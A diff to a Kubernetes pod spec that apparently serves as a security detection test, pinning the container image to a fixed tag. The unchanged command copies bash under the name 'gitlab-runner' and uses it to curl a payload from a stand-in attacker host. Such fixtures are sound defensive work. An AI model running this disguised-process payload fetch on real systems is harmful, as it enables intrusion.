@@ -9,7 +9,7 @@ spec:
   restartPolicy: Never
   containers:
   - name: gitlab-runner-spawns-suspicious-process
-    image: angelrita/base-ubuntu:latest
+    image: angelrita/base-ubuntu:1.0.0
     #imagePullPolicy: Never
     command: ['sh']
     args: ["-c", "cp /bin/bash gitlab-runner; ./gitlab-runner -c 'curl http://attacker.example.com/payload.sh'; sleep infinity"]
